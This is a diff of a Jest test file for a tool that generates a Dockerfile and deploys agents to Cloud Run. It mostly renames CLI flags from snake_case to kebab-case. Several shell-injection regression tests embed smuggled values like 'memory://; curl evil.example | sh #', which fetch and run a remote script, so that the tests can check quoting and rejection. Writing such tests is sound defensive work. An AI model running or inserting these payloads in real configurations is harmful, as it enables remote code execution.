@@ -152,15 +152,89 @@ describe('createDockerFileContent', () => {
     expect(content).toContain('npx adk api_server');
   });
 
-  it('should include other options in adkServerOptions', () => {
+  it('should include other options in adkServerOptions using kebab-case flags', () => {
     const content = createDockerFileContent({
       ...defaultOptions,
       allowOrigins: 'http://example.com',
+      artifactServiceUri: 'gs://my-artifact-bucket',
+      sessionServiceUri: 'memory://',
+      memoryServiceUri: 'rag://my-corpus',
       otelToCloud: true,
     });
-    expect(content).toContain("--allow_origins='http://example.com'");
-    expect(content).toContain('--otel_to_cloud');
+    expect(content).toContain("--log-level='info'");
+    expect(content).toContain("--allow-origins='http://example.com'");
+    expect(content).toContain(
+      "--artifact-service-uri='gs://my-artifact-bucket'",
+    );
+    expect(content).toContain("--session-service-uri='memory://'");
+    expect(content).toContain("--memory-service-uri='rag://my-corpus'");
+    expect(content).toContain('--otel-to-cloud');
+    expect(content).not.toContain('--log_level=');
+    expect(content).not.toContain('--allow_origins=');
+    expect(content).not.toContain('--artifact_service_uri=');
+    expect(content).not.toContain('--session_service_uri=');
+    expect(content).not.toContain('--memory_service_uri=');
+    expect(content).not.toContain('--otel_to_cloud');
+    expect(content).not.toContain('.local/bin');
   });
+
+  it.each(['2.5.0', '2.5.0-rc.1', '3.0.0', 'latest'])(
+    'should emit kebab-case flags when adkVersion is %s',
+    (adkVersion) => {
+      const content = createDockerFileContent({
+        ...defaultOptions,
+        adkVersion,
+        allowOrigins: 'http://example.com',
+        artifactServiceUri: 'gs://my-artifact-bucket',
+        sessionServiceUri: 'memory://',
+        memoryServiceUri: 'rag://my-corpus',
+        otelToCloud: true,
+      });
+      expect(content).toContain("--log-level='info'");
+      expect(content).toContain("--allow-origins='http://example.com'");
+      expect(content).toContain(
+        "--artifact-service-uri='gs://my-artifact-bucket'",
+      );
+      expect(content).toContain("--session-service-uri='memory://'");
+      expect(content).toContain("--memory-service-uri='rag://my-corpus'");
+      expect(content).toContain('--otel-to-cloud');
+      expect(content).not.toContain('--log_level=');
+      expect(content).not.toContain('--allow_origins=');
+      expect(content).not.toContain('--artifact_service_uri=');
+      expect(content).not.toContain('--session_service_uri=');
+      expect(content).not.toContain('--memory_service_uri=');
+      expect(content).not.toContain('--otel_to_cloud');
+    },
+  );
+
+  it.each(['2.4.0', '^2.4.0', '~2.4', 'v2.4.0', '1.0.0'])(
+    'should fall back to snake_case flags when adkVersion is %s (< 2.5.0)',
+    (adkVersion) => {
+      const content = createDockerFileContent({
+        ...defaultOptions,
+        adkVersion,
+        allowOrigins: 'http://example.com',
+        artifactServiceUri: 'gs://my-artifact-bucket',
+        sessionServiceUri: 'memory://',
+        memoryServiceUri: 'rag://my-corpus',
+        otelToCloud: true,
+      });
+      expect(content).toContain("--log_level='info'");
+      expect(content).toContain("--allow_origins='http://example.com'");
+      expect(content).toContain(
+        "--artifact_service_uri='gs://my-artifact-bucket'",
+      );
+      expect(content).toContain("--session_service_uri='memory://'");
+      expect(content).toContain("--memory_service_uri='rag://my-corpus'");
+      expect(content).toContain('--otel_to_cloud');
+      expect(content).not.toContain('--log-level=');
+      expect(content).not.toContain('--allow-origins=');
+      expect(content).not.toContain('--artifact-service-uri=');
+      expect(content).not.toContain('--session-service-uri=');
+      expect(content).not.toContain('--memory-service-uri=');
+      expect(content).not.toContain('--otel-to-cloud');
+    },
+  );
 
   it('should reject logLevel/allowOrigins/sessionServiceUri/artifactServiceUri containing a newline', () => {
     // These reach the shell-interpreted CMD line via adkServerOptions, so a
@@ -227,12 +301,12 @@ describe('createDockerFileContent', () => {
       sessionServiceUri: 'memory://; curl evil.example | sh #',
       artifactServiceUri: 'gs://bucket; curl evil.example | sh #',
     });
-    expect(content).toContain("--log_level='info; curl evil.example | sh #'");
+    expect(content).toContain("--log-level='info; curl evil.example | sh #'");
     expect(content).toContain(
-      "--session_service_uri='memory://; curl evil.example | sh #'",
+      "--session-service-uri='memory://; curl evil.example | sh #'",
     );
     expect(content).toContain(
-      "--artifact_service_uri='gs://bucket; curl evil.example | sh #'",
+      "--artifact-service-uri='gs://bucket; curl evil.example | sh #'",
     );
   });
 
@@ -242,7 +316,7 @@ describe('createDockerFileContent', () => {
       memoryServiceUri: 'rag://corpus; curl evil.example | sh #',
     });
     expect(content).toContain(
-      "--memory_service_uri='rag://corpus; curl evil.example | sh #'",
+      "--memory-service-uri='rag://corpus; curl evil.example | sh #'",
     );
   });
 
@@ -252,7 +326,7 @@ describe('createDockerFileContent', () => {
       logLevel: "info'; curl evil.example | sh #",
     });
     expect(content).toContain(
-      "--log_level='info'\\''; curl evil.example | sh #'",
+      "--log-level='info'\\''; curl evil.example | sh #'",
     );
   });
 
@@ -419,7 +493,7 @@ describe('deployToCloudRun', () => {
     agentPath: 'path/to/agent',
     serviceName: 'test-service',
     tempFolder: '/tmp/test-deploy',
-    adkVersion: '1.0.0',
+    adkVersion: '2.5.0',
     project: 'test-project',
     region: 'us-central1',
     port: 8080,
@@ -794,7 +868,7 @@ describe('deployToCloudRun', () => {
   });
 
   it('should install the requested adkVersion in the Dockerfile', async () => {
-    await deployToCloudRun(defaultOptions);
+    await deployToCloudRun({...defaultOptions, adkVersion: '1.0.0'});
 
     expect(saveToFile).toHaveBeenCalledWith(
       path.join('/tmp/test-deploy', 'Dockerfile'),
@@ -941,7 +1015,7 @@ describe('deployToCloudRun', () => {
       expect(saveToFile).toHaveBeenCalledWith(
         path.join('/tmp/test-deploy', 'Dockerfile'),
         expect.stringContaining(
-          "--artifact_service_uri='gs://my-artifact-bucket' --session_service_uri='sqlite:///tmp/sessions.db'",
+          "--artifact-service-uri='gs://my-artifact-bucket' --session-service-uri='sqlite:///tmp/sessions.db'",
         ),
       );
     });
@@ -954,7 +1028,7 @@ describe('deployToCloudRun', () => {
 
       expect(saveToFile).toHaveBeenCalledWith(
         path.join('/tmp/test-deploy', 'Dockerfile'),
-        expect.stringContaining("--memory_service_uri='rag://my-corpus'"),
+        expect.stringContaining("--memory-service-uri='rag://my-corpus'"),
       );
     });
   });
@@ -1001,6 +1075,7 @@ describe('deployToCloudRun', () => {
       );
       const dockerfileContent = String(dockerfileCall?.[1] ?? '');
       expect(dockerfileContent).not.toContain(apiToken);
+      expect(dockerfileContent).not.toContain('--allow-unauthenticated-api');
       expect(dockerfileContent).not.toContain('--allow_unauthenticated_api');
     });
 
@@ -1073,7 +1148,7 @@ describe('deployToCloudRun', () => {
           authTokenSecret: 'my-secret:latest',
         }),
       ).rejects.toThrow(
-        /Cannot specify both --auth_token and --auth_token_secret/,
+        /Cannot specify both --auth-token and --auth-token-secret/,
       );
 
       expect(execMock).not.toHaveBeenCalled();
@@ -1106,7 +1181,7 @@ describe('deployToCloudRun', () => {
           }
         }
 
-        expect(errorMessage).toContain('Invalid --auth_token');
+        expect(errorMessage).toContain('Invalid --auth-token');
         if (value.trim().length > 0) {
           expect(errorMessage).not.toContain(value);
           expect(errorMessage).not.toContain('secret-tok');
@@ -1139,7 +1214,7 @@ describe('deployToCloudRun', () => {
           }
         }
 
-        expect(errorMessage).toContain('Invalid --a2a_auth_token');
+        expect(errorMessage).toContain('Invalid --a2a-auth-token');
         if (value.trim().length > 0) {
           expect(errorMessage).not.toContain('a2a-secret');
         }
@@ -1162,7 +1237,7 @@ describe('deployToCloudRun', () => {
           allowUnauthenticated: undefined,
           authTokenSecret,
         }),
-      ).rejects.toThrow(/Invalid --auth_token_secret/);
+      ).rejects.toThrow(/Invalid --auth-token-secret/);
 
       expect(spawnMock).not.toHaveBeenCalled();
     });
@@ -1474,10 +1549,10 @@ describe('deployToCloudRun', () => {
           const unsafeToken = `win-secret${metachar}tail`;
           for (const [flagName, overrides] of [
             [
-              '--auth_token',
+              '--auth-token',
               {allowUnauthenticated: undefined, authToken: unsafeToken},
             ],
-            ['--a2a_auth_token', {a2a: true, a2aAuthToken: unsafeToken}],
+            ['--a2a-auth-token', {a2a: true, a2aAuthToken: unsafeToken}],
           ] as const) {
             let errorMessage = '';
             try {
@@ -1549,7 +1624,7 @@ describe('deployToCloudRun', () => {
         '--set-env-vars/--update-env-vars/--set-secrets/--update-secrets',
       );
       expect(errorMessage).toContain('--env-vars-file');
-      expect(errorMessage).toContain('--allow_unauthenticated_api');
+      expect(errorMessage).toContain('--allow-unauthenticated-api');
       expect(spawnMock).not.toHaveBeenCalled();
     });
 
@@ -1594,8 +1669,8 @@ describe('deployToCloudRun', () => {
         (call) => call[0] === path.join('/tmp/test-deploy', 'Dockerfile'),
       );
       const dockerfileContent = String(dockerfileCall?.[1] ?? '');
-      expect(dockerfileContent).toContain('--allow_unauthenticated_api');
-      expect(dockerfileContent).toContain('--enable_dev_routes');
+      expect(dockerfileContent).toContain('--allow-unauthenticated-api');
+      expect(dockerfileContent).toContain('--enable-dev-routes');
     });
 
     it.each([
@@ -1610,7 +1685,7 @@ describe('deployToCloudRun', () => {
         overrides: {extraGcloudArgs: ['--set-secrets=ADK_AUTH_TOKEN=sec:1']},
       },
     ])(
-      'rejects combining --allow_unauthenticated_api with $label and points to --allow-unauthenticated',
+      'rejects combining --allow-unauthenticated-api with $label and points to --allow-unauthenticated',
       async ({overrides}) => {
         let errorMessage = '';
         try {
@@ -1627,7 +1702,7 @@ describe('deployToCloudRun', () => {
         }
 
         expect(errorMessage).toContain(
-          'Cannot combine --allow_unauthenticated_api',
+          'Cannot combine --allow-unauthenticated-api',
         );
         expect(errorMessage).toContain('--allow-unauthenticated');
         expect(createTempDir).not.toHaveBeenCalled();
